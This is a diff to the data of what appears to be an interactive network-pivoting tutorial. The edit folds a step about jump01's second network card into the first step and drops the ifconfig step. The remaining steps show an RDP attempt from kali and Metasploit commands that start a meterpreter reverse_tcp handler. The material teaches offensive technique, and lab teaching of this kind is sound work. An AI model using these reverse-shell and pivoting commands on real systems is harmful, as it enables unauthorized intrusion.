@@ -12,12 +12,9 @@ chips:{
  w1:{h:'W',s:0,t:'TermService (RDP)',sk:'0.0.0.0:3389',l:1}},
 steps:[
 {h:'kali has no route to ws01',ca:['a1','p3','w1'],hl:['a1'],
- x:'You can log in to jump01 with ssh. xfreerdp on kali tries to connect to ws01, but kali has no route to that network.',
+ x:'You can log in to jump01 with ssh. xfreerdp on kali tries to connect to ws01, but kali has no route to that network. jump01 has a second network card on ws01\'s network, so it can be the pivot.',
  cmd:'kali$ xfreerdp /v:10.40.10.30 /u:operator',
  f:[{p:['a1','Ak'],t:'SYN → 10.40.10.30:3389',k:'new',x:1,xt:'no route'}]},
-{h:'jump01 has a second network card',hl:['p3'],
- x:'On jump01, <code>ifconfig</code> shows two network cards. The second one is on ws01\'s network, so jump01 can be the pivot.',
- cmd:'jump01$ ifconfig   # eth0 and eth1'},
 {h:'The handler waits for jump01',ca:['a3'],hl:['a3'],
  x:'In msfconsole, you start a handler that listens on port 5555 of kali and waits for jump01 to connect.',
  cmd:'msf > use exploit/multi/handler\nmsf > set payload linux/x64/meterpreter/reverse_tcp\nmsf > set LHOST 0.0.0.0\nmsf > set LPORT 5555\nmsf > run -j'},
